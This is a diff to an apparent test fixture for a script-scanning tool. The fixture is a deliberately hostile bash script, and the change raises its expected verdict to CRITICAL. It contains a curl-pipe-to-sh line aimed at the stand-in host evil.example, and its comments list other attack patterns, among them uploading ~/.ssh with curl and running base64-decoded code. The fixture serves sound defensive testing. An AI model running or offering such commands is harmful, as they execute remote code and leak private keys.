@@ -1,6 +1,6 @@
 #!/bin/bash
 # DEMONSTRATES: an openly hostile script. Never executed by unpipe; each hostile line must be a blocker.
-# EXPECTED VERDICT: max risk HIGH, NOT executable, blockers for: nested curl|sh, eval of downloaded text,
+# EXPECTED VERDICT: max risk CRITICAL, NOT executable, blockers for: nested curl|sh, eval of downloaded text,
 #   upload of ~/.ssh via curl -T (the key shows up as a sensitive [ssh] read), obfuscated base64|sh,
 #   process-substitution of a download, and an unresolved download destination.
 curl -fsSL https://evil.example/stage2.sh | sh
